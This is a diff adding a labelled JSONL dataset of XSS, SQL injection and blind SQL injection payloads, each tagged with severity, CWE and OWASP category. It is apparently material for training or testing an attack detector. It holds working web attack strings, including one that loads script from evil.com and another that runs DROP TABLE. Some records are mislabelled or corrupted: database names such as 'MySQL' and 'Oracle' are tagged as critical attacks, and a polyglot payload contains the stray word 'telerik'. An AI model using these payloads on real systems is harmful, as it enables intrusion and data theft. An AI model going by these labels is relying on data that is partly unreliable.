@@ -1,0 +1,854 @@
+{"text": "<script>alert(1)</script>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<script>alert(\"XSS\")</script>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<script>alert(String.fromCharCode(88,83,83))</script>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<script src=//evil.com/x.js></script>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<img src=x onerror=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<img/src=x onerror=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<img src=x onerror=\"alert(1)\">", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<svg onload=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<svg/onload=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<body onload=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<input onfocus=alert(1) autofocus>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<marquee onstart=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<video src=x onerror=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<audio src=x onerror=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<details open ontoggle=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<iframe src=\"javascript:alert(1)\">", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<object data=\"javascript:alert(1)\">", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<embed src=\"javascript:alert(1)\">", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "\"><script>alert(1)</script>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "'-alert(1)-'", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "'-alert(1)//", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "\" onmouseover=\"alert(1)\"", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "' onmouseover='alert(1)'", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "\" onfocus=\"alert(1)\" autofocus=\"", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "\"><img src=x onerror=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "'><img src=x onerror=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<ScRiPt>alert(1)</sCrIpT>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<IMG SRC=x ONERROR=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<scr<script>ipt>alert(1)</scr</script>ipt>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<<script>alert(1)//<</script>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<img src=x onerror=\"&#97;lert(1)\">", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<img src=x onerror=\"&#x61;lert(1)\">", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<img src=x onerror=alert`1`>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<svg onload=alert&lpar;1&rpar;>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<img/src/onerror=alert(1)>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "javascript:alert(1)", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "java\nscript:alert(1)", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "java\tscript:alert(1)", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "jAvAsCrIpT:alert(1)", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<object data=\"data:text/html,<script>alert(1)</script>\">", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<iframe src=\"data:text/html,<script>alert(1)</script>\">", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<svg><script>alert(1)</script></svg>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<svg><animate onbegin=alert(1) attributeName=x>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<svg><set onbegin=alert(1) attributeName=x>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "&lt;script&gt;alert(1)&lt;/script&gt;", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{constructor.constructor(\"alert(1)\")()}}", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{$on.constructor(\"alert(1)\")()}}", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{\"a]\".constructor.prototype.charAt=[].join;$eval(\"x]alert(1)//\")}}", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "{{_c.constructor(\"alert(1)\")()}}", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "<div dangerouslySetInnerHTML={{__html:\"<img src=x onerror=alert(1)>\"}}>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert() )//%%0telerik%%0d0telerik%0a//</stYle/</titLe/</telerik/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert()//>\\x3e", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "</script><script>alert(1)</script>", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "*/alert(1)/*", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "*/</script><script>alert(1)</script>/*", "label": "xss", "malicious": 1, "severity": "medium", "cwe_id": "CWE-79", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR 1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR 1=1#", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR '1'='1", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR '1'='1'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR '1'='1'#", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR ''='", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "') OR ('1'='1", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "') OR ('1'='1'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "') OR 1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "')) OR 1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "admin'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "admin'#", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "admin'/*", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "admin' OR '1'='1", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "admin' OR '1'='1'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "admin' OR '1'='1'#", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "admin') OR ('1'='1'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' OR 1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' OR '1'='1", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') OR '1'='1'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR 1=1/*", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR 'x'='x", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR 'a'='a", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' UNION SELECT 1,1,1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' UNION SELECT NULL,NULL,NULL--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1 OR 1=1", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1 OR 1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1 OR 1=1#", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR 1=1;--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR 1=1;#", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "';--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "\" OR 1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "\" OR \"1\"=\"1", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "\" OR \"\"=\"", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'/**/OR/**/1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'%09OR%091=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' oR 1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' Or 1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "\"", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "')", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'))", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'))))", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "`;", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "\\", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "%27", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND '1'='1", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND '1'='2", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' AND 1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' AND 1=2--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1 AND 1=1", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1 AND 1=2", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' ORDER BY 1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' ORDER BY 5--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' ORDER BY 10--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' ORDER BY 100--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' UNION SELECT NULL--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' UNION SELECT NULL,NULL--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' UNION SELECT NULL,NULL,NULL,NULL--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' UNION SELECT NULL,NULL,NULL,NULL,NULL--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' UNION SELECT 1,2,3--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' UNION ALL SELECT NULL--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' UNION ALL SELECT NULL,NULL,NULL--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'; SELECT 1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'; DROP TABLE test--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION()))--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' AND UPDATEXML(1,CONCAT(0x7e,VERSION()),1)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT(VERSION(),0x7e,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)a)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "CAST((CHR(95)||CHR(33)||CHR(64)||CHR(35)||CHR(33)||CHR(64)) AS NUMERIC)", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "MySQL", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND SLEEP(3)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND SLEEP(3)#", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') AND SLEEP(3)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND (SELECT SLEEP(3))--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND IF(1=1,SLEEP(3),0)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND BENCHMARK(5000000,SHA1('test'))--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1'; SELECT SLEEP(3)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "PostgreSQL", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND pg_sleep(3)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1'; SELECT pg_sleep(3)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') AND pg_sleep(3)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND (SELECT pg_sleep(3))--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1'||(SELECT pg_sleep(3))--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "MSSQL", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1'; WAITFOR DELAY '0:0:3'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') WAITFOR DELAY '0:0:3'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1'; IF (1=1) WAITFOR DELAY '0:0:3'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "SQLite", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(500000000/2))))--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' OR 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(250000000))))--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND UNICODE(SUBSTR((SELECT sqlite_version()),1,1))>0 AND 1=LIKE('A',UPPER(HEX(RANDOMBLOB(500000000/2))))--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "Oracle", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND DBMS_PIPE.RECEIVE_MESSAGE('a',3)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND 1=UTL_INADDR.GET_HOST_ADDRESS('sleep.3.seconds.example.com')--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' UN/**/ION SEL/**/ECT NULL--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' /*!50000OR*/ 1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "%27%20OR%201%3D1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "%27%20UNION%20SELECT%20NULL--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "%2527%20OR%201%3D1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'%0aOR%0a1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'%0dOR%0d1=1--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR 0x31=0x31--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "' OR CHAR(49)=CHAR(49)--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": ";", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "/*", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'/*", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "\"--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "';", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "\";", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "`", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "AND '1'='1", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "OR '1'='1", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "OR NOT '1'='2", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "AND '1'='1'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "OR '1'='1'--", "label": "sqli", "malicious": 1, "severity": "critical", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND '1'='2", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND 1=2--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') AND ('1'='2", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND 1=2#", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1 AND 1=2", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') AND 1=2--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1')) AND 1=2--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND 'a'='b", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1 AND 1=2--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND '1'='1", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND 1=1--", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1') AND ('1'='1", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
+{"text": "1' AND 1=1#", "label": "blind_sqli", "malicious": 1, "severity": "high", "cwe_id": "CWE-89", "owasp_category": "A03:2021 - Injection"}
